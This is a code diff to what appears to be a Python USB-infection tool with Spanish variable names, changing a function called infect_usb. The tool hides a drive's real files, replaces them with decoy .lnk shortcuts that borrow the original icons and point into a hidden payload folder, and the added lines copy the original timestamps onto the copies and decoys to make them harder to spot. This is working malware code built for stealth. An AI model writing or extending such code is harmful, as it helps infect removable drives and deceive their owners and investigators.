@@ -941,6 +941,11 @@ def infect_usb(usb: Path, source: Path | None = None,
                             shutil.copytree(real, dst_real, dirs_exist_ok=True)
                         else:
                             dst_real.write_bytes(real.read_bytes())
+                        try:
+                            st = real.stat()
+                            os.utime(dst_real, ns=(st.st_atime_ns, st.st_mtime_ns))
+                        except OSError:
+                            pass
                         items_para_lnk.append(real)
                         reales_a_ocultar.append(real)
                         vistos_nombres.add(real.name)
@@ -965,7 +970,7 @@ def infect_usb(usb: Path, source: Path | None = None,
                 tmp_lnk_dir = payload / "_lnk_tmp"
                 tmp_lnk_dir.mkdir(parents=True, exist_ok=True)
                 specs_lnk: list[tuple[Path, str, str]] = []
-                pares_lnk: list[tuple[Path, Path]] = []
+                pares_lnk: list[tuple[Path, Path, Path]] = []
                 for item in items_para_lnk:
                     ico_path = icons_dir / f"{item.name}.ico"
                     if _extraer_icono_archivo(item, ico_path):
@@ -975,15 +980,20 @@ def infect_usb(usb: Path, source: Path | None = None,
                     rel_target = f"{PAYLOAD_DIRNAME}\\{PAYLOAD_HIDDEN_SUBDIRNAME}\\{item.name}"
                     tmp_lnk = tmp_lnk_dir / f"{item.name}.lnk"
                     specs_lnk.append((tmp_lnk, rel_target, icono))
-                    pares_lnk.append((tmp_lnk, usb / f"{item.name}.lnk"))
+                    pares_lnk.append((tmp_lnk, usb / f"{item.name}.lnk", item))
                 esperados_decoys = len(specs_lnk)
                 creados_tmp = set(_crear_accesos_directos_decoy(specs_lnk))
                 for real in reales_a_ocultar:
                     _ocultar_ruta(real)
                 decoys_nombres = []
-                for tmp_lnk, dst_lnk in pares_lnk:
+                for tmp_lnk, dst_lnk, orig_item in pares_lnk:
                     if tmp_lnk.name in creados_tmp and tmp_lnk.exists():
                         try:
+                            try:
+                                st = orig_item.stat()
+                                os.utime(tmp_lnk, ns=(st.st_atime_ns, st.st_mtime_ns))
+                            except OSError:
+                                pass
                             os.replace(tmp_lnk, dst_lnk)
                             decoys_nombres.append(dst_lnk.name)
                         except OSError:
